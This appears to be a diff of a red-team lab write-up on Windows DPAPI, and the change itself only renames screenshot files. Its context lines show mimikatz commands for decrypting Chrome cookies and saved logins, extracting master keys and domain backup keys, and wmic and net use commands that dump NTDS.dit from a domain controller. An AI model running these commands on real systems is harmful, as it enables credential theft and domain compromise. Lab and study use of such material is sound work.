@@ -166,7 +166,7 @@ dpapi::chrome /in:"%localappdata%\Google\Chrome\User Data\Default\Cookies"
 ```
 
 
-![](../.assets/labs/Screenshot_from_2019-04-13_15-31-49.png)
+![](../.assets/labs/dpapi-01.png)
 
 Or Chrome's saved credentials:
 
@@ -176,7 +176,7 @@ dpapi::chrome /in:"%localappdata%\Google\Chrome\User Data\Default\Login Data" /u
 ```
 
 
-![](../.assets/labs/Screenshot_from_2019-04-13_15-34-29.png)
+![](../.assets/labs/dpapi-02.png)
 
 ## Protecting and Unprotecting Data
 
@@ -193,7 +193,7 @@ dpapi::protect /data:"spotless"
 dpapi::blob /in:"c:\users\mantvydas\desktop\spotless.bin" /unprotect
 ```
 
-![](../.assets/labs/Screenshot_from_2019-04-13_15-43-02.webp)
+![](../.assets/labs/dpapi-03.webp)
 
 ## Decrypting Other User's Secrets
 
@@ -208,7 +208,7 @@ dpapi::chrome /in:"c:\users\spotless.offense\appdata\local\Google\Chrome\User Da
 
 As mentioned, we see an error message suggesting `CryptUnprotectData` is having some issues decrypting the requested secrets:
 
-![](../.assets/labs/Screenshot_from_2019-04-13_15-55-38.png)
+![](../.assets/labs/dpapi-04.png)
 
 If you escalated privilges, you can try looking for the master key in memory:
 
@@ -219,7 +219,7 @@ sekurlsa::dpapi
 
 
 
-![](../.assets/labs/Screenshot_from_2019-04-13_16-03-34.png)
+![](../.assets/labs/dpapi-05.png)
 
 
 **File: `attacker@victim`**
@@ -228,7 +228,7 @@ dpapi::chrome /in:"c:\users\spotless.offense\appdata\local\Google\Chrome\User Da
 ```
 
 
-![](../.assets/labs/Screenshot_from_2019-04-13_16-05-55.png)
+![](../.assets/labs/dpapi-06.png)
 
 Additionally, note that if the user is not logged on, but you have their password, just spawn a process with their creds and repeat the above steps to retrieve their secrets.
 
@@ -242,7 +242,7 @@ dpapi::masterkey /in:"C:\Users\spotless.OFFENSE\AppData\Roaming\Microsoft\Protec
 ```
 
 
-![](../.assets/labs/Screenshot_from_2019-04-13_18-02-42.webp)
+![](../.assets/labs/dpapi-07.webp)
 
 ## Extracting DPAPI Backup Keys with Domain Admin
 
@@ -256,7 +256,7 @@ lsadump::backupkeys /system:dc01.offense.local /export
 ```
 
 
-![](../.assets/labs/Screenshot_from_2019-04-13_16-57-55.png)
+![](../.assets/labs/dpapi-08.png)
 
 
 **File: `attacker@victim`**
@@ -265,7 +265,7 @@ dpapi::masterkey /in:"C:\Users\spotless.OFFENSE\AppData\Roaming\Microsoft\Protec
 ```
 
 
-![](../.assets/labs/Screenshot_from_2019-04-13_17-11-48.png)
+![](../.assets/labs/dpapi-09.png)
 
 
 **File: `attacker@victim`**
@@ -274,7 +274,7 @@ dpapi::chrome /in:"c:\users\spotless.offense\appdata\local\Google\Chrome\User Da
 ```
 
 
-![](../.assets/labs/Screenshot_from_2019-04-13_17-16-47.png)
+![](../.assets/labs/dpapi-10.png)
 
 ## Using DPAPIs to Encrypt / Decrypt Data in C++
 
@@ -305,7 +305,7 @@ int main()
 ```
 
 
-![](../.assets/labs/Screenshot_from_2019-04-13_20-30-47.png)
+![](../.assets/labs/dpapi-11.png)
 
 We can now try to decrypt our binary blob file using mimikatz as we did earlier with:
 
@@ -315,7 +315,7 @@ dpapi::blob /in:"c:\users\mantvydas\desktop\encrypted.bin" /unprotect
 
 
 
-![](../.assets/labs/Screenshot_from_2019-04-13_20-31-58.webp)
+![](../.assets/labs/dpapi-12.webp)
 
 We can see the decryption produced the following output:
 
@@ -366,17 +366,17 @@ int main()
 
 We can see that the decryption was successful:
 
-![](../.assets/labs/Screenshot_from_2019-04-13_21-21-26.webp)
+![](../.assets/labs/dpapi-13.webp)
 
 ### Decrypting Remote Desktop Connection Manager Passwords from .rdg
 
 It's possible to decrypt passwords from an .rdg file that is used by Remote Desktop Connection Manager and below shows the process.
 
 
-![](../.assets/labs/Screenshot_from_2019-04-17_19-45-00.png)
+![](../.assets/labs/dpapi-14.png)
 
 
-![](../.assets/labs/Screenshot_from_2019-04-17_19-45-47.png)
+![](../.assets/labs/dpapi-15.png)
 
 Let's decode the base64:
 
@@ -385,13 +385,13 @@ echo AQAAANCMnd8BFdERjHoAwE/Cl+sBAAAA0odLHavOPUOnyENNv8ru+gAAAAACAAAAAAAQZgAAAAE
 ```
 
 
-![](../.assets/labs/Screenshot_from_2019-04-17_19-52-36.webp)
+![](../.assets/labs/dpapi-16.webp)
 
 
-![](../.assets/labs/Screenshot_from_2019-04-17_19-58-54.png)
+![](../.assets/labs/dpapi-17.png)
 
 
-![](../.assets/labs/Screenshot_from_2019-04-17_20-05-04.webp)
+![](../.assets/labs/dpapi-18.webp)
 
 Same technique could be used to decrypt Chrome's cookies/logins, wifi passwords and whatever else Windows stores encrypted with DPAPI.
 
@@ -427,7 +427,7 @@ wmic /node:dc01 /user:administrator@offense /password:123456 process call create
 ```
 
 
-![](../.assets/labs/Annotation_2019-05-23_213609.png)
+![](../.assets/labs/dpapi-19.png)
 
 Copy the NTDS.dit, SYSTEM and SECURITY hives to C:\temp on the DC01:
 
@@ -439,7 +439,7 @@ wmic /node:dc01 /user:administrator@offense /password:123456 process call create
 
 Below shows the above command executed on the attacking machine (right) and the files being dumped to c:\temp on the DC01 on the left:
 
-![](../.assets/labs/dc-dump_1_.gif)
+![](../.assets/labs/dpapi-20.gif)
 
 Mount the DC01\c$\temp locally in order to retrieve the dumped files:
 
@@ -449,7 +449,7 @@ net use j: \\dc01\c$\temp /user:administrator 123456; dir j:\
 ```
 
 
-![](../.assets/labs/Annotation_2019-05-23_222654.png)
+![](../.assets/labs/dpapi-21.png)
 
 Now, of you go extracting hashes with secretsdump as shown here:
 
@@ -459,19 +459,19 @@ ntds.dit-enumeration.md
 
 A quick note for defenders on the proces ancestry:
 
-![](../.assets/labs/Annotation_2019-05-23_213352.png)
+![](../.assets/labs/dpapi-22.png)
 
 and of course commandlines:
 
-![](../.assets/labs/Annotation_2019-05-23_223432.png)
+![](../.assets/labs/dpapi-23.png)
 
 as well as service states:
 
-![](../.assets/labs/Annotation_2019-05-23_223157.png)
+![](../.assets/labs/dpapi-24.png)
 
 ...and of course the lateral movement piece:
 
-![](../.assets/labs/Annotation_2019-05-23_230027.png)
+![](../.assets/labs/dpapi-25.png)
 
 ## References
 
